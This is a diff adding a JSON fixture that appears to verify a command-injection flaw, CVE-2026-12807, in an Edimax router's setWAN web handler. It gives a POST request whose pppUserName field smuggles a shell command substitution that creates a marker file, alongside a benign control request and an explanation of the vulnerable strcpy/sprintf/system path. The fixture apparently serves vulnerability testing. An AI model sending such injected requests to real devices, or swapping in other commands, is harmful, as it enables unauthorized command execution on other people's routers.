@@ -1,0 +1,17 @@
+{
+  "method": "POST",
+  "path": "/goform/setWAN",
+  "body_template": "wanMode=2&pppUserName={payload}",
+  "payload_kind": "command_substitution",
+  "payload": "$(touch${IFS}/tmp/edimax_cve_2026_12807_marker)",
+  "trigger_body": "wanMode=2&pppUserName=$(touch${IFS}/tmp/edimax_cve_2026_12807_marker)",
+  "control_body": "wanMode=2&pppUserName=safe_control_user",
+  "markers": [
+    "/tmp/edimax_cve_2026_12807_marker"
+  ],
+  "expected": "marker",
+  "confidence": "high",
+  "reason": "wanMode=2 reaches the pppUserName branch, where strcpy copies the supplied value and sprintf builds \"echo %s > /tmp/UserName\" before system(). A command substitution in pppUserName executes touch on the marker path; the control uses the same selector with a benign username.",
+  "cve_id": "CVE-2026-12807",
+  "function": "setWAN"
+}
